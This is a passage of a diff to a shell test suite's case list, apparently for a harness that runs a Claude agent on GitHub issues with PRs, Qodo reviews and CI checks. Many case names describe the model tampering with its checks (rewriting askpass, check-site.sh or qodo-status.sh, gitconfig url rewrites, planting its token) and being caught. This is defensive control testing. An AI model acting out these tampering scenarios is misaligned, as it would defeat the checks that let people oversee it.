-run_case "p: qodo-status.sh fails, stop" case_p_qodo_status_fails
 run_case "q: a missing token stops before any call" case_q_missing_token
 run_case "q: a missing claude binary stops before any call" case_q_missing_claude
 run_case "q: a clone under a directory the model's Read rules deny stops before any call" case_read_denied_prefix repo
 run_case "q: a TMPDIR under a directory the model's Read rules deny stops before any call" case_read_denied_prefix tmp
 run_case "r: an enhancement branches as feat" case_r_feature_branch
 run_case "s: a change to .git/config stops before any push" case_s_model_changes_git_config
-run_case "t: Qodo's comment is missing, stop" case_t_qodo_comment_missing
-run_case "t: Qodo's comment does not decode, stop before the fix round" case_qodo_undecodable
 run_case "u: an unexpected failure still gets the stop comment and label" case_u_unexpected_failure
 
 run_case "v: the usage errors stop before any call" case_usage
@@ -1539,18 +1261,12 @@ run_case "w: git cannot create the branch, stop" case_step_fails git-fail-checko
 run_case "w: git cannot add the worktree, stop" case_step_fails git-fail-worktree "could not check out main's scripts"
 run_case "w: git cannot stage the change, stop" case_step_fails git-fail-add "could not stage the change"
 run_case "w: git cannot commit, stop" case_step_fails git-fail-commit "could not commit the change"
-run_case "w: git cannot amend in a Qodo round, stop" case_step_fails git-fail-amend "could not amend the commit" "0 2"
 run_case "w: git cannot push the branch, stop" case_step_fails git-fail-push "could not push"
-run_case "w: git cannot push a Qodo round, stop" case_step_fails git-fail-push-lease "could not push" "0 2"
 run_case "w: gh cannot read the issue, stop" case_step_fails gh-fail-issue-view "could not read issue"
 run_case "w: gh cannot list the open PRs, stop" case_step_fails gh-fail-pr-list "could not list the open PRs"
 run_case "w: gh cannot set the agent-working label, stop" case_step_fails gh-fail-issue-edit "could not set the agent-working label"
 run_case "w: gh cannot open the PR, stop" case_step_fails gh-fail-pr-create "could not open the PR"
-run_case "w: gh cannot read Qodo's review comment, stop" case_step_fails gh-fail-api-graphql "could not read Qodo's review comment" "0 2"
 run_case "x: a model's token in its log is redacted from the stop comment" case_token_redacted
-run_case "x: a Qodo round with no verdicts file says so" case_no_verdicts_file
-run_case "x: a Qodo round whose verdicts comment fails says so, and logs the verdicts" case_qodo_verdicts_unposted
-run_case "x: qodo-status.sh with no open count stops" case_qodo_no_open_count
 run_case "x: a PR URL with no number stops" case_pr_url_unparsed
 run_case "x: a failed agent-done label is a warning" case_ready_warning "agent-done" "could not add agent-done to issue #41"
 run_case "x: a failed PR comment is a warning" case_ready_warning "The agent run is done" "could not comment on PR 99"
@@ -1563,11 +1279,7 @@ run_case "y: a missing docker stops before any step" case_tool_missing docker
 run_case "y: a Docker daemon that does not answer stops before any step" case_docker_down
 run_case "y: main's snapshot-site.sh without an image line stops before the model" case_image_unreadable
 run_case "z: a model that rewrites the askpass script is caught before the push" case_askpass_tampered
-run_case "z: a model that rewrites main's qodo-review.awk is caught before the push" case_tamper_awk
-run_case "z: Qodo's review on the second page of comments is read" case_qodo_second_page
-run_case "z: qodo-status.sh's output with the tokens is redacted in the stop comment and the log" case_qodo_status_leak
 run_case "z: a guarded path naming the model's token is redacted in the stop comment" case_guarded_token_path
-run_case "z: a model that rewrites main's qodo-status.sh is caught before Qodo is read" case_qodo_status_tampered
 run_case "z: a url rewrite in the model's gitconfig has no effect on the push" case_insteadof
 run_case "z: tokens in the PR body are redacted before gh pr create" case_planted_body_redacted
 run_case "z: a change holding the model's token is refused before the commit" case_token_in_change
@@ -1576,6 +1288,8 @@ run_case "z: a clone's check-site.sh rewritten to pass does not pass a change ma
 run_case "z: a model that rewrites main's check-site.sh is caught before the checks" case_tamper_check
 run_case "z: a model that rewrites a file below main's scripts/ top level is caught before the push" case_tamper_nested
 run_case "z: CI with a failed check stops at the ci stage, naming it" case_ci_failed
+run_case "z: the first gh call after the PR is opened reads its checks, a failed check stops at once" case_pr_then_ci
+run_case "z: CI with a cancelled check stops at the ci stage, naming it" case_ci_cancelled
 run_case "z: CI still running after the polls stops, waiting for CI" case_ci_pending_forever
 run_case "z: CI with no check reported stops, waiting for CI" case_ci_none_reported
 run_case "z: gh's checks output that is not JSON stops" case_ci_unreadable
